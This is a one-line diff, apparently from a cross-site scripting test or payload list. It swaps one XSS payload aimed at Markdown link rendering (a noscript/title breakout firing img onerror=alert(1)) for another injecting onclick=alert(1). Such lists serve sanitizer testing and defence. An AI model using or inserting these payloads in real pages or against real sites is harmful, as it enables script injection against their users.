@@ -1,1 +1,1 @@
-[XSS]("><noscript><p title="</noscript><img src=x onerror=alert(1)>">)
+[XSS](" onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//)
